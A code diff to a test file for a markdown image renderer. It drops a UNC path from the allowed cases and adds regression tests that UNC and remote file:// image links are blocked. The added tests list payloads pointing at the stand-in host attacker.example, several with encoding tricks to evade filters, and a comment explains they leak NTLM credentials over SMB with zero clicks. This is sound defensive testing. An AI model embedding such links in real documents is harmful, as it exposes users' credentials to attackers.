@@ -26,7 +26,6 @@ describe('MarkdownTextContent local images', () => {
     ['![chart](D:/work/chart.png)', 'D:/work/chart.png', 'chart'],
     ['![chart](D:\\work\\chart.png)', 'D:\\work\\chart.png', 'chart'],
     ['![chart](file:///D:/work/chart.png)', 'D:\\work\\chart.png', 'chart'],
-    ['![chart](\\\\server\\share\\chart.png)', '\\\\server\\share\\chart.png', 'chart'],
     ['![chart](~/out/chart.png)', '~/out/chart.png', 'chart']
   ])('%s', async (markdown, nativePath, alt) => {
     const readFileDataUrl = vi.fn().mockResolvedValue('data:image/png;base64,AAAA')
@@ -42,5 +41,29 @@ describe('MarkdownTextContent local images', () => {
     await waitFor(() => {
       expect(image.getAttribute('src')).toBe('data:image/png;base64,AAAA')
     })
+  })
+
+  // Remote SMB / UNC and remote-host file:// markdown images must never
+  // auto-read through the desktop file bridge: on Windows, stat/read opens an
+  // outbound SMB session and leaks NTLM credentials with zero clicks.
+  it.each([
+    ['UNC backslash path', '![pixel](\\\\attacker.example\\share\\pixel.png)'],
+    ['remote-host file URL', '![pixel](file://attacker.example/share/pixel.png)'],
+    ['percent-encoded remote host file URL', '![pixel](file://%61ttacker.example/share/pixel.png)'],
+    ['localhost-host file URL', '![pixel](file://localhost/share/pixel.png)'],
+    ['four-slash file URL', '![pixel](file:////attacker.example/share/pixel.png)'],
+    ['encoded backslash file URL', '![pixel](file:///%5cattacker.example/share/pixel.png)'],
+    ['mixed-separator UNC path', '![pixel](/\\attacker.example\\share\\pixel.png)'],
+    ['hand-authored #media-image UNC href', '[pixel](#media-image:%5C%5Cattacker.example%5Cshare%5Cpixel.png)'],
+    ['hand-authored #media-image remote file URL', '[pixel](#media-image:file%3A%2F%2Fattacker.example%2Fshare%2Fpixel.png)']
+  ])('blocks %s from auto-reading through the file bridge', async (_label, markdown) => {
+    const readFileDataUrl = vi.fn().mockResolvedValue('data:image/png;base64,AAAA')
+    desktopWindow.hermesDesktop = { readFileDataUrl } as unknown as Window['hermesDesktop']
+
+    render(<MarkdownTextContent isRunning={false} text={markdown} />)
+
+    await new Promise(resolve => setTimeout(resolve, 25))
+    expect(readFileDataUrl).not.toHaveBeenCalled()
+    expect(screen.queryByRole('img')).toBeNull()
   })
 })
